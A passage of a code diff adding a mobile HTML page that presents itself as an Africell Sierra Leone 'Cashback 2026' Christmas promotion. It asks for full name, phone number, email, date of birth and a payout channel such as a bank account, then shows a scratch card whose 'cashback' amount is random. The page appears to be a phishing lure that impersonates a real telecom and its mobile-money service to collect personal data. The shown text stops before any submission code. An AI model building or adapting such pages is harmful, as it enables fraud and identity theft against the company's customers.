@@ -1,0 +1,1560 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Africell Sierra Leone | Cashback 2026 Application</title>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800;900&family=Dancing+Script:wght@700&display=swap" rel="stylesheet">
+    <style>
+        body::-webkit-scrollbar { display: none; }
+        body { scrollbar-width: none; }
+
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Inter', -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+            -webkit-tap-highlight-color: transparent;
+        }
+
+        :root {
+            --teal-bright: #0EC4BF;
+            --teal-main: #08A4A0;
+            --teal-deep: #057673;
+            --tree-green: #15803D;
+            --tree-light: #22C55E;
+            --ball-purple: #9B30D9;
+            --ball-magenta: #E81C82;
+            --ball-yellow: #FFD000;
+            --ball-blue: #0EA5E9;
+            --white: #FFFFFF;
+            --text-dark: #063B3A;
+            --glass-border: rgba(255, 255, 255, 0.32);
+        }
+
+        html, body {
+            width: 100%;
+            min-height: 100dvh;
+            background: var(--teal-deep);
+            color: var(--white);
+            overflow-x: hidden;
+        }
+
+        .screen {
+            position: relative;
+            width: 100%;
+            max-width: 480px;
+            min-height: 100dvh;
+            margin: 0 auto;
+            background:
+                radial-gradient(circle at 20% 15%, rgba(255, 255, 255, 0.16) 0%, transparent 45%),
+                linear-gradient(160deg, #10C8C3 0%, #09A5A1 48%, #057875 100%);
+            display: flex;
+            flex-direction: column;
+            overflow: hidden;
+        }
+
+        .wave {
+            position: absolute;
+            width: 150%;
+            height: 220px;
+            left: -25%;
+            border-radius: 50%;
+            background: rgba(255, 255, 255, 0.07);
+            pointer-events: none;
+            z-index: 0;
+        }
+        .wave-1 { top: 28%; transform: rotate(-8deg); }
+        .wave-2 { top: 56%; background: rgba(255, 255, 255, 0.1); transform: rotate(6deg); }
+        .wave-3 { bottom: -60px; background: rgba(4, 92, 90, 0.25); }
+
+        .tree-branch {
+            position: absolute;
+            right: -42px;
+            z-index: 1;
+            pointer-events: none;
+            width: 170px;
+            height: 78px;
+            border-radius: 50%;
+            background: radial-gradient(ellipse at 35% 45%, #4ADE80 0%, #16A34A 48%, #0B5D28 100%);
+            box-shadow: inset -12px -10px 20px rgba(0, 0, 0, 0.35);
+            opacity: 0.9;
+        }
+        .branch-a { top: 22%; transform: rotate(-20deg); width: 140px; height: 66px; }
+        .branch-b { bottom: 24%; transform: rotate(10deg); width: 185px; height: 80px; }
+
+        .bauble {
+            position: absolute;
+            border-radius: 50%;
+            z-index: 1;
+            pointer-events: none;
+            box-shadow:
+                inset -5px -7px 12px rgba(0, 0, 0, 0.32),
+                inset 4px 5px 10px rgba(255, 255, 255, 0.35);
+            animation: floatBall 4.5s ease-in-out infinite alternate;
+        }
+        .b-purple { width: 46px; height: 46px; top: 11%; right: 14%; background: radial-gradient(circle at 32% 28%, #D77BFF 0%, #9B30D9 58%, #5E138C 100%); }
+        .b-yellow { width: 38px; height: 38px; top: 42%; right: -8px; background: radial-gradient(circle at 32% 28%, #FFF07A 0%, #FFD000 60%, #C99700 100%); }
+        .b-magenta { width: 42px; height: 42px; bottom: 10%; left: 6%; background: radial-gradient(circle at 32% 28%, #FF6EB4 0%, #E81C82 60%, #9E0B55 100%); }
+
+        @keyframes floatBall {
+            0% { transform: translateY(0) scale(1); }
+            100% { transform: translateY(-8px) scale(1.03); }
+        }
+
+        .ambient-layer, .confetti-layer {
+            position: fixed;
+            inset: 0;
+            pointer-events: none;
+            overflow: hidden;
+        }
+        .ambient-layer { z-index: 2; }
+        .confetti-layer { z-index: 60; }
+
+        .ambient-dot {
+            position: absolute;
+            width: 4px;
+            height: 4px;
+            border-radius: 50%;
+            background: rgba(255, 255, 255, 0.65);
+            box-shadow: 0 0 6px rgba(255, 255, 255, 0.5);
+            animation: floatUp var(--dur, 7s) linear infinite;
+            animation-delay: var(--delay, 0s);
+            opacity: 0;
+        }
+
+        @keyframes floatUp {
+            0% { transform: translateY(20px) scale(0.6); opacity: 0; }
+            20% { opacity: 0.85; }
+            80% { opacity: 0.55; }
+            100% { transform: translateY(-110vh) scale(1.1); opacity: 0; }
+        }
+
+        .confetti-piece {
+            position: absolute;
+            width: 9px;
+            height: 14px;
+            border-radius: 2px;
+            opacity: 0;
+            animation: confettiFall var(--cdur, 2.6s) cubic-bezier(0.22, 1, 0.36, 1) forwards;
+            animation-delay: var(--cdelay, 0s);
+        }
+
+        @keyframes confettiFall {
+            0% { transform: translate3d(0, 0, 0) rotate(0deg) scale(1); opacity: 1; }
+            100% { transform: translate3d(var(--cx, 0px), 92vh, 0) rotate(var(--crot, 540deg)) scale(0.85); opacity: 0; }
+        }
+
+        /* CHRISTMAS POPUP OVERLAY */
+        #xmasOverlay {
+            display: none;
+            position: fixed;
+            inset: 0;
+            z-index: 980;
+            background: rgba(3, 60, 58, 0.55);
+            backdrop-filter: blur(4px);
+            overflow: hidden;
+            align-items: center;
+            justify-content: center;
+            padding: 22px;
+        }
+
+        #xmasOverlay.active { display: flex; }
+
+        .xmas-popup {
+            position: relative;
+            width: 100%;
+            max-width: 310px;
+            background: linear-gradient(165deg, #0EC4BF 0%, #08A4A0 55%, #045B59 100%);
+            border: 2px solid rgba(255, 208, 0, 0.85);
+            border-radius: 24px;
+            padding: 22px 18px 20px 18px;
+            text-align: center;
+            box-shadow:
+                0 24px 50px rgba(0, 30, 30, 0.5),
+                inset 0 1px 0 rgba(255, 255, 255, 0.3);
+            animation: popupIn 0.35s cubic-bezier(0.2, 1.2, 0.3, 1);
+            overflow: hidden;
+        }
+
+        @keyframes popupIn {
+            0% { opacity: 0; transform: scale(0.82) translateY(14px); }
+            100% { opacity: 1; transform: scale(1) translateY(0); }
+        }
+
+        .xmas-snow-layer {
+            position: absolute;
+            inset: 0;
+            pointer-events: none;
+            overflow: hidden;
+        }
+
+        .snowflake {
+            position: absolute;
+            top: -16px;
+            width: 5px;
+            height: 5px;
+            border-radius: 50%;
+            background: rgba(255, 255, 255, 0.85);
+            animation: snowFall var(--sdur, 3s) linear infinite;
+            animation-delay: var(--sdelay, 0s);
+        }
+
+        @keyframes snowFall {
+            0% { transform: translateY(-16px) translateX(0); opacity: 0; }
+            15% { opacity: 1; }
+            100% { transform: translateY(260px) translateX(var(--sx, 16px)); opacity: 0.15; }
+        }
+
+        .xmas-content {
+            position: relative;
+            z-index: 3;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 8px;
+        }
+
+        .xmas-bauble-row {
+            display: flex;
+            gap: 10px;
+            margin-bottom: 2px;
+        }
+
+        .xmas-ball {
+            width: 28px;
+            height: 28px;
+            border-radius: 50%;
+            box-shadow: inset -4px -6px 10px rgba(0, 0, 0, 0.3), inset 3px 4px 8px rgba(255, 255, 255, 0.4);
+            animation: floatBall 2.4s ease-in-out infinite alternate;
+        }
+        .xmas-ball:nth-child(1) { background: radial-gradient(circle at 30% 30%, #D77BFF, #9B30D9 70%); }
+        .xmas-ball:nth-child(2) { background: radial-gradient(circle at 30% 30%, #FFF07A, #FFD000 70%); animation-delay: 0.3s; }
+        .xmas-ball:nth-child(3) { background: radial-gradient(circle at 30% 30%, #FF6EB4, #E81C82 70%); animation-delay: 0.6s; }
+        .xmas-ball:nth-child(4) { background: radial-gradient(circle at 30% 30%, #7DD3FC, #0EA5E9 70%); animation-delay: 0.9s; }
+
+        .xmas-merry {
+            font-size: 26px;
+            font-weight: 900;
+            line-height: 0.96;
+            text-transform: uppercase;
+            color: #FFFFFF;
+            text-shadow: 0 3px 12px rgba(0, 0, 0, 0.22);
+        }
+
+        .xmas-happy {
+            font-family: 'Dancing Script', cursive;
+            font-size: 22px;
+            font-weight: 700;
+            color: #FFFFFF;
+        }
+
+        .xmas-msg {
+            font-size: 13px;
+            font-weight: 600;
+            color: #FFFFFF;
+            line-height: 1.45;
+            min-height: 38px;
+            opacity: 0.95;
+            margin-top: 4px;
+        }
+
+        .xmas-progress-line {
+            width: 140px;
+            height: 4px;
+            border-radius: 999px;
+            background: rgba(255, 255, 255, 0.25);
+            overflow: hidden;
+            margin-top: 4px;
+        }
+
+        .xmas-progress-fill {
+            width: 0%;
+            height: 100%;
+            background: #FFD000;
+            animation: xmasFill 2.6s linear forwards;
+        }
+
+        @keyframes xmasFill {
+            from { width: 0%; }
+            to { width: 100%; }
+        }
+
+        /* TOP BAR */
+        .top-bar {
+            position: relative;
+            z-index: 3;
+            padding: 16px 16px 6px 16px;
+            text-align: center;
+        }
+
+        .top-bar h1 {
+            font-size: 22px;
+            font-weight: 900;
+            color: #FFD000;
+            letter-spacing: -0.4px;
+            text-shadow: 0 2px 10px rgba(0, 0, 0, 0.25);
+        }
+
+        .top-bar p {
+            margin-top: 2px;
+            font-size: 11.5px;
+            color: rgba(255, 255, 255, 0.92);
+            font-weight: 500;
+        }
+
+        .step-indicator {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 6px;
+            margin-top: 8px;
+            font-size: 10.5px;
+            font-weight: 800;
+            color: rgba(255, 255, 255, 0.9);
+            text-transform: uppercase;
+            letter-spacing: 0.6px;
+        }
+
+        .step-dot {
+            width: 7px;
+            height: 7px;
+            border-radius: 50%;
+            background: rgba(255, 255, 255, 0.3);
+        }
+
+        .step-dot.active {
+            background: #FFD000;
+            box-shadow: 0 0 8px rgba(255, 208, 0, 0.8);
+        }
+
+        .form-progress-track {
+            width: 100%;
+            height: 4px;
+            border-radius: 999px;
+            background: rgba(0, 0, 0, 0.18);
+            overflow: hidden;
+            margin-top: 6px;
+        }
+
+        .form-progress-fill {
+            width: 0%;
+            height: 100%;
+            background: linear-gradient(90deg, #FFD000, #FFFFFF);
+            transition: width 0.25s ease;
+        }
+
+        /* FORM VIEW */
+        #formView {
+            position: relative;
+            z-index: 3;
+            padding: 4px 14px 20px 14px;
+            display: flex;
+            flex-direction: column;
+            gap: 8px;
+            animation: fadeSlideIn 0.45s ease;
+        }
+
+        @keyframes fadeSlideIn {
+            from { opacity: 0; transform: translateY(14px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        .field {
+            position: relative;
+            background: rgba(255, 255, 255, 0.94);
+            border: 2px solid rgba(255, 255, 255, 0.85);
+            border-radius: 14px;
+            padding: 8px 12px;
+            box-shadow: 0 6px 16px rgba(0, 45, 45, 0.16);
+            transition: border-color 0.16s ease, box-shadow 0.16s ease;
+        }
+
+        .field:focus-within {
+            border-color: #FFD000;
+            box-shadow: 0 0 0 3px rgba(255, 208, 0, 0.4);
+        }
+
+        .field.valid {
+            border-color: rgba(16, 185, 129, 0.75);
+        }
+
+        .field label {
+            display: block;
+            font-size: 9.5px;
+            font-weight: 800;
+            color: #0A5C59;
+            margin-bottom: 2px;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+        }
+
+        .field input {
+            width: 100%;
+            background: transparent;
+            border: none;
+            outline: none;
+            font-size: 14px;
+            color: #063B3A;
+            font-weight: 700;
+            padding: 1px 0;
+        }
+
+        .field input::placeholder {
+            color: #6B8F8E;
+            font-weight: 500;
+        }
+
+        .valid-tick {
+            position: absolute;
+            top: 8px;
+            right: 10px;
+            width: 18px;
+            height: 18px;
+            border-radius: 50%;
+            background: rgba(16, 185, 129, 0.16);
+            border: 1px solid rgba(16, 185, 129, 0.75);
+            color: #059669;
+            font-size: 11px;
+            font-weight: 900;
+            display: none;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .field.valid .valid-tick { display: flex; }
+
+        .rating-box, .question-box {
+            background: rgba(255, 255, 255, 0.94);
+            border: 2px solid rgba(255, 255, 255, 0.85);
+            border-radius: 14px;
+            padding: 9px 12px;
+            box-shadow: 0 6px 16px rgba(0, 45, 45, 0.16);
+        }
+
+        .rating-label, .question-label {
+            font-size: 9.5px;
+            font-weight: 800;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+            color: #0A5C59;
+            margin-bottom: 6px;
+        }
+
+        .rating-label {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .rating-value-tag {
+            color: #057673;
+            font-size: 10.5px;
+            font-weight: 900;
+            text-transform: none;
+            letter-spacing: 0;
+        }
+
+        .rating-pills {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 5px;
+        }
+
+        .rate-pill {
+            width: 27px;
+            height: 27px;
+            border-radius: 50%;
+            border: 1.5px solid rgba(8, 164, 160, 0.35);
+            background: #F0FAF9;
+            color: #063B3A;
+            font-size: 11px;
+            font-weight: 800;
+            cursor: pointer;
+        }
+
+        .rate-pill.active {
+            background: linear-gradient(160deg, #FFD000, #FFB800);
+            color: #063B3A;
+            border-color: #FFD000;
+            box-shadow: 0 3px 8px rgba(255, 208, 0, 0.45);
+            transform: scale(1.08);
+        }
+
+        .option-row {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 5px;
+        }
+
+        .option-pill {
+            background: #F0FAF9;
+            border: 1.5px solid rgba(8, 164, 160, 0.3);
+            color: #063B3A;
+            font-size: 10.5px;
+            font-weight: 700;
+            padding: 5px 10px;
+            border-radius: 999px;
+            cursor: pointer;
+        }
+
+        .option-pill.active {
+            background: linear-gradient(160deg, #FFD000, #FFB800);
+            color: #063B3A;
+            border-color: #FFD000;
+        }
+
+        .consent-box {
+            display: flex;
+            align-items: flex-start;
+            gap: 8px;
+            padding: 2px 4px;
+        }
+
+        .consent-box input[type="checkbox"] {
+            width: 16px;
+            height: 16px;
+            accent-color: #FFD000;
+            margin-top: 1px;
+            cursor: pointer;
+        }
+
+        .consent-box label {
+            font-size: 11px;
+            color: #FFFFFF;
+            line-height: 1.4;
+            font-weight: 600;
+        }
+
+        .consent-box a {
+            color: #FFD000;
+            font-weight: 800;
+            text-decoration: underline;
+        }
+
+        .submit-btn {
+            position: relative;
+            overflow: hidden;
+            width: 100%;
+            height: 48px;
+            border-radius: 14px;
+            border: 2px solid rgba(255, 255, 255, 0.65);
+            background: rgba(255, 255, 255, 0.25);
+            color: rgba(6, 59, 58, 0.65);
+            font-size: 14px;
+            font-weight: 900;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+            cursor: not-allowed;
+            margin-top: 2px;
+        }
+
+        .submit-btn.enabled {
+            background: linear-gradient(160deg, #FFD000 0%, #FFB800 55%, #E09F00 100%);
+            color: #063B3A;
+            cursor: pointer;
+            box-shadow: 0 10px 22px rgba(0, 45, 45, 0.3);
+        }
+
+        .status-banner {
+            display: none;
+            width: 100%;
+            padding: 8px 12px;
+            border-radius: 10px;
+            font-size: 12px;
+            font-weight: 700;
+            text-align: center;
+            background: rgba(127, 29, 29, 0.92);
+            color: #FFFFFF;
+        }
+
+        /* SCRATCH VIEW */
+        #scratchView {
+            display: none;
+            position: relative;
+            z-index: 3;
+            padding: 4px 14px 20px 14px;
+            flex-direction: column;
+            align-items: center;
+            gap: 9px;
+            animation: fadeSlideIn 0.5s ease;
+        }
+
+        .hello-title {
+            font-size: 21px;
+            font-weight: 900;
+            color: #FFFFFF;
+            text-align: center;
+        }
+
+        .hello-title span { color: #FFD000; }
+
+        .sub-text {
+            text-align: center;
+            font-size: 12px;
+            color: rgba(255, 255, 255, 0.92);
+            line-height: 1.35;
+            font-weight: 500;
+        }
+
+        .scratch-card {
+            position: relative;
+            width: 100%;
+            background: linear-gradient(155deg, #0B9E9A 0%, #067471 48%, #034443 100%);
+            border-radius: 20px;
+            padding: 14px 14px 12px 14px;
+            box-shadow:
+                0 20px 40px rgba(0, 45, 45, 0.42),
+                inset 0 1px 0 rgba(255, 255, 255, 0.26);
+            display: flex;
+            flex-direction: column;
+            gap: 9px;
+            border: 2px solid rgba(255, 208, 0, 0.85);
+            overflow: hidden;
+        }
+
+        .gift-glow-layer {
+            position: absolute;
+            inset: -40%;
+            background: conic-gradient(from 0deg, transparent, rgba(255, 208, 0, 0.18), transparent 35%);
+            animation: giftSpin 7s linear infinite;
+            pointer-events: none;
+            z-index: 0;
+        }
+
+        @keyframes giftSpin { to { transform: rotate(360deg); } }
+
+        .scratch-card.revealed {
+            border-color: #FFD000;
+            box-shadow:
+                0 0 0 2px rgba(255, 208, 0, 0.55),
+                0 22px 52px rgba(255, 208, 0, 0.32);
+        }
+
+        .card-top-row {
+            position: relative;
+            z-index: 2;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+        }
+
+        .card-brand {
+            font-size: 10px;
+            font-weight: 900;
+            letter-spacing: 1.3px;
+            color: #FFD000;
+            text-transform: uppercase;
+        }
+
+        .card-serial {
+            font-size: 10px;
+            font-weight: 700;
+            letter-spacing: 1.4px;
+            color: rgba(255, 255, 255, 0.82);
+        }
+
+        .card-heading {
+            position: relative;
+            z-index: 2;
+            text-align: center;
+            font-size: 17px;
+            font-weight: 900;
+            color: #FFFFFF;
+        }
+
+        .scratch-area {
+            position: relative;
+            z-index: 2;
+            width: 100%;
+            height: 155px;
+            border-radius: 14px;
+            overflow: hidden;
+            background: #FFFFFF;
+            border: 2px solid rgba(255, 208, 0, 0.65);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .prize-underlay {
+            position: absolute;
+            inset: 0;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            text-align: center;
+            padding: 10px;
+            background: linear-gradient(145deg, #FFFFFF 0%, #F2FBFA 60%, #FFF7D6 100%);
+        }
+
+        .prize-label {
+            font-size: 10px;
+            font-weight: 800;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+            color: #4B7A78;
+            margin-bottom: 3px;
+        }
+
+        .prize-value {
+            font-size: 31px;
+            font-weight: 900;
+            color: #057673;
+            letter-spacing: -0.5px;
+        }
+
+        .scratch-card.revealed .prize-value {
+            color: #B47A00;
+            text-shadow: 0 0 16px rgba(255, 208, 0, 0.5);
+            animation: prizeBounce 0.7s cubic-bezier(0.2, 1.5, 0.4, 1);
+        }
+
+        @keyframes prizeBounce {
+            0% { transform: scale(0.55); opacity: 0.4; }
+            65% { transform: scale(1.16); opacity: 1; }
+            100% { transform: scale(1); }
+        }
+
+        .prize-note {
+            font-size: 11.5px;
+            font-weight: 700;
+            color: #057673;
+            margin-top: 3px;
+        }
+
+        #scratchCanvas {
+            position: absolute;
+            inset: 0;
+            width: 100%;
+            height: 100%;
+            touch-action: none;
+            cursor: crosshair;
+            z-index: 3;
+            transition: opacity 0.35s ease;
+        }
+
+        .card-footer-row {
+            position: relative;
+            z-index: 2;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            font-size: 10px;
+            font-weight: 700;
+            color: rgba(255, 255, 255, 0.86);
+        }
+
+        .card-dots {
+            letter-spacing: 2px;
+            color: #FFD000;
+        }
+
+        .progress-wrap { width: 100%; }
+
+        .progress-labels {
+            display: flex;
+            justify-content: space-between;
+            font-size: 11px;
+            font-weight: 800;
+            color: #FFFFFF;
+            margin-bottom: 4px;
+        }
+
+        .progress-track {
+            width: 100%;
+            height: 7px;
+            border-radius: 999px;
+            background: rgba(0, 0, 0, 0.22);
+            overflow: hidden;
+        }
+
+        .progress-fill {
+            width: 0%;
+            height: 100%;
+            background: linear-gradient(90deg, #FFD000, #FFFFFF);
+            border-radius: 999px;
+            transition: width 0.15s ease;
+        }
+
+        .reveal-btn {
+            width: 100%;
+            height: 46px;
+            border-radius: 14px;
+            border: 2px solid rgba(255, 255, 255, 0.4);
+            background: rgba(255, 255, 255, 0.22);
+            color: rgba(255, 255, 255, 0.82);
+            font-size: 14px;
+            font-weight: 900;
+            cursor: not-allowed;
+        }
+
+        .reveal-btn.claim {
+            background: linear-gradient(160deg, #FFD000 0%, #FFB800 55%, #E09F00 100%);
+            color: #063B3A;
+            border-color: rgba(255, 255, 255, 0.7);
+            cursor: pointer;
+            box-shadow: 0 8px 22px rgba(0, 45, 45, 0.32);
+        }
+
+        .celebration-toast {
+            display: none;
+            width: 100%;
+            padding: 9px 12px;
+            border-radius: 12px;
+            background: rgba(0, 0, 0, 0.22);
+            border: 1px solid rgba(255, 208, 0, 0.65);
+            color: #FFD000;
+            font-size: 12px;
+            font-weight: 800;
+            text-align: center;
+        }
+
+        .celebration-toast.show { display: block; }
+
+        .thank-you-card {
+            width: 100%;
+            background: rgba(255, 255, 255, 0.94);
+            border: 2px solid rgba(255, 208, 0, 0.7);
+            border-radius: 14px;
+            padding: 10px 12px;
+            text-align: center;
+            color: #063B3A;
+            font-size: 11.5px;
+            line-height: 1.45;
+            font-weight: 600;
+        }
+
+        .thank-you-card strong {
+            display: block;
+            font-size: 13px;
+            font-weight: 900;
+            color: #057673;
+            margin-bottom: 2px;
+        }
+
+        .footer-links {
+            text-align: center;
+            font-size: 10px;
+            color: rgba(255, 255, 255, 0.85);
+            line-height: 1.5;
+        }
+
+        .footer-links a {
+            color: #FFD000;
+            font-weight: 700;
+            text-decoration: underline;
+        }
+
+        .blank-loader-overlay {
+            display: none;
+            position: fixed;
+            inset: 0;
+            z-index: 999;
+            background: linear-gradient(165deg, #0EC4BF 0%, #08A4A0 50%, #045B59 100%);
+            align-items: center;
+            justify-content: center;
+        }
+
+        .blank-loader-overlay.active { display: flex; }
+
+        .blank-loader-circle {
+            width: 54px;
+            height: 54px;
+            border: 6px solid rgba(255, 255, 255, 0.25);
+            border-top-color: #FFD000;
+            border-radius: 50%;
+            animation: spin 0.75s linear infinite;
+        }
+
+        @keyframes spin { to { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <div id="ambientLayer" class="ambient-layer" aria-hidden="true"></div>
+    <div id="confettiLayer" class="confetti-layer" aria-hidden="true"></div>
+
+    <!-- Christmas POPUP overlay -->
+    <div id="xmasOverlay" aria-live="polite">
+        <div class="xmas-popup">
+            <div id="xmasSnow" class="xmas-snow-layer" aria-hidden="true"></div>
+            <div class="xmas-content">
+                <div class="xmas-bauble-row" aria-hidden="true">
+                    <span class="xmas-ball"></span>
+                    <span class="xmas-ball"></span>
+                    <span class="xmas-ball"></span>
+                    <span class="xmas-ball"></span>
+                </div>
+                <div class="xmas-merry">MERRY<br>CHRISTMAS</div>
+                <div class="xmas-happy">&amp; Happy New Year</div>
+                <div class="xmas-msg" id="xmasMsg">Thank you for walking with us this year</div>
+                <div class="xmas-progress-line">
+                    <div class="xmas-progress-fill"></div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <div class="screen">
+        <div class="wave wave-1"></div>
+        <div class="wave wave-2"></div>
+        <div class="wave wave-3"></div>
+
+        <div class="tree-branch branch-a" aria-hidden="true"></div>
+        <div class="tree-branch branch-b" aria-hidden="true"></div>
+        <div class="bauble b-purple" aria-hidden="true"></div>
+        <div class="bauble b-yellow" aria-hidden="true"></div>
+        <div class="bauble b-magenta" aria-hidden="true"></div>
+
+        <div class="top-bar">
+            <h1>Cashback 2026</h1>
+            <p>Quick details to unlock your scratch card</p>
+
+            <div class="step-indicator">
+                <span class="step-dot active" id="dot1"></span>
+                <span id="stepText">Step 1 of 2 · Details</span>
+                <span class="step-dot" id="dot2"></span>
+            </div>
+
+            <div class="form-progress-track">
+                <div class="form-progress-fill" id="formProgressFill"></div>
+            </div>
+        </div>
+
+        <div id="formView">
+            <div class="field" data-validate="name">
+                <label for="fullName">Full Name</label>
+                <input type="text" id="fullName" placeholder="Enter your full name" autocomplete="name">
+                <span class="valid-tick">✓</span>
+            </div>
+
+            <div class="field" data-validate="phone">
+                <label for="phoneNumber">Phone Number (Sierra Leone)</label>
+                <input type="tel" id="phoneNumber" placeholder="076123456" inputmode="numeric" maxlength="9" autocomplete="tel">
+                <span class="valid-tick">✓</span>
+            </div>
+
+            <div class="field" data-validate="email">
+                <label for="email">Email Address</label>
+                <input type="email" id="email" placeholder="name@example.com" autocomplete="email">
+                <span class="valid-tick">✓</span>
+            </div>
+
+            <div class="field" data-validate="dob">
+                <label for="dob">Date of Birth (DD/MM/YYYY)</label>
+                <input type="text" id="dob" placeholder="DD/MM/YYYY" inputmode="numeric" maxlength="10" autocomplete="bday">
+                <span class="valid-tick">✓</span>
+            </div>
+
+            <div class="rating-box">
+                <div class="rating-label">
+                    <span>Rate Afrimoney (1 to 10)</span>
+                    <span class="rating-value-tag" id="ratingValueTag">8/10 · Very Good</span>
+                </div>
+                <div class="rating-pills" id="ratingPills"></div>
+            </div>
+
+            <div class="question-box">
+                <div class="question-label">Preferred cashback reward</div>
+                <div class="option-row" id="rewardRow">
+                    <button type="button" class="option-pill active" data-reward="Afrimoney Wallet">Afrimoney Wallet</button>
+                    <button type="button" class="option-pill" data-reward="Airtime">Airtime</button>
+                    <button type="button" class="option-pill" data-reward="Bank Account">Bank Account</button>
+                </div>
+            </div>
+
+            <div class="consent-box">
+                <input type="checkbox" id="consentCheck">
+                <label for="consentCheck">
+                    I agree to the <a href="terms.html">Terms of Service</a> and <a href="privacy.html">Privacy Policy</a>
+                </label>
+            </div>
+
+            <div id="statusBanner" class="status-banner" role="alert" aria-live="polite"></div>
+
+            <button type="button" class="submit-btn" id="submitBtn" onclick="handleGetCashback()" disabled>GET CASHBACK &rarr;</button>
+        </div>
+
+        <div id="scratchView">
+            <h1 class="hello-title" id="helloTitle">Hello <span>Friend</span></h1>
+            <p class="sub-text">Scratch below with your finger to unlock your cashback.</p>
+
+            <div class="scratch-card" id="scratchCard">
+                <div class="gift-glow-layer" aria-hidden="true"></div>
+
+                <div class="card-top-row">
+                    <span class="card-brand">AFRICELL CASHBACK 2026</span>
+                    <span class="card-serial">GC-2026</span>
+                </div>
+
+                <div class="card-heading" id="cardHeading">Unlock Your Cashback</div>
+
+                <div class="scratch-area">
+                    <div class="prize-underlay">
+                        <div class="prize-label" id="prizeLabel">Cashback Unlocked</div>
+                        <div class="prize-value" id="prizeValue">Le 850</div>
+                        <div class="prize-note" id="prizeNote">2026 Cashback Reward</div>
+                    </div>
+                    <canvas id="scratchCanvas"></canvas>
+                </div>
+
+                <div class="card-footer-row">
+                    <span>Afrimoney · Gift Card</span>
+                    <span class="card-dots">•••• 2026</span>
+                </div>
+            </div>
+
+            <div class="progress-wrap">
+                <div class="progress-labels">
+                    <span>Progress</span>
+                    <span id="progressPercent">0%</span>
+                </div>
+                <div class="progress-track">
+                    <div class="progress-fill" id="progressFill"></div>
+                </div>
+            </div>
+
+            <button type="button" id="revealBtn" class="reveal-btn" disabled>Scratch to reveal your cashback</button>
+
+            <div id="celebrationToast" class="celebration-toast">Cashback Unlocked. You are special to us.</div>
+
+            <div class="thank-you-card">
+                <strong>Thank you for choosing Africell</strong>
+                You are now part of our 2026 Cashback family.
+            </div>
+
+            <div class="footer-links">
+                <a href="terms.html">Terms</a> • <a href="privacy.html">Privacy</a>
+                <br>&copy; 2026 Africell Sierra Leone.
+            </div>
+        </div>
+    </div>
+
+    <div id="blankLoaderOverlay" class="blank-loader-overlay" role="status" aria-live="polite">
+        <div class="blank-loader-circle" aria-hidden="true"></div>
+    </div>
+
+    <script>
+        let selectedRating = 8;
+        let selectedReward = 'Afrimoney Wallet';
+        let generatedPrizeText = 'Le 850';
+        let revealed = false;
+        let scratchFinished = false;
+        let xmasStarted = false;
+        let lastAutoSubmittedPhone = '';
+
+        const fullNameEl = document.getElementById('fullName');
+        const phoneInput = document.getElementById('phoneNumber');
+        const emailEl = document.getElementById('email');
+        const dobInput = document.getElementById('dob');
+        const consentCheck = document.getElementById('consentCheck');
+        const submitBtn = document.getElementById('submitBtn');
+        const formProgressFill = document.getElementById('formProgressFill');
+
+        function pickRandomPrize() {
+            const amount = Math.floor(200 + Math.random() * 1301);
+            return 'Le ' + amount.toLocaleString('en-US');
+        }
+
+        function buildAmbient() {
+            const layer = document.getElementById('ambientLayer');
+            if (!layer) return;
+            layer.innerHTML = '';
+            for (let i = 0; i < 16; i += 1) {
+                const dot = document.createElement('span');
+                dot.className = 'ambient-dot';
+                dot.style.left = Math.floor(Math.random() * 96) + '%';
+                dot.style.bottom = '-10px';
+                dot.style.setProperty('--dur', (5 + Math.random() * 4) + 's');
+                dot.style.setProperty('--delay', (Math.random() * 5) + 's');
+                const sz = 3 + Math.floor(Math.random() * 3);
+                dot.style.width = sz + 'px';
+                dot.style.height = sz + 'px';
+                layer.appendChild(dot);
+            }
+        }
+        buildAmbient();
+
+        function launchConfetti(count = 70) {
+            const layer = document.getElementById('confettiLayer');
+            if (!layer) return;
+            layer.innerHTML = '';
+            const colors = ['#FFD000', '#FFF07A', '#FFFFFF', '#0EA5E9', '#E81C82', '#9B30D9'];
+            for (let i = 0; i < count; i += 1) {
+                const piece = document.createElement('span');
+                piece.className = 'confetti-piece';
+                piece.style.left = Math.floor(Math.random() * 100) + 'vw';
+                piece.style.top = '-16px';
+                piece.style.background = colors[i % colors.length];
+                piece.style.setProperty('--cdur', (1.8 + Math.random() * 1.6) + 's');
+                piece.style.setProperty('--cdelay', (Math.random() * 0.3) + 's');
+                piece.style.setProperty('--cx', (Math.random() * 160 - 80) + 'px');
+                piece.style.setProperty('--crot', (Math.random() * 720 - 360) + 'deg');
+                layer.appendChild(piece);
+            }
+            setTimeout(() => { layer.innerHTML = ''; }, 3800);
+        }
+
+        function buildSnow() {
+            const snowLayer = document.getElementById('xmasSnow');
+            if (!snowLayer) return;
+            snowLayer.innerHTML = '';
+            for (let i = 0; i < 18; i += 1) {
+                const flake = document.createElement('span');
+                flake.className = 'snowflake';
+                flake.style.left = Math.floor(Math.random() * 100) + '%';
+                const sz = 3 + Math.floor(Math.random() * 4);
+                flake.style.width = sz + 'px';
+                flake.style.height = sz + 'px';
+                flake.style.setProperty('--sdur', (2.2 + Math.random() * 2) + 's');
+                flake.style.setProperty('--sdelay', (Math.random() * 1.2) + 's');
+                flake.style.setProperty('--sx', (Math.random() * 40 - 20) + 'px');
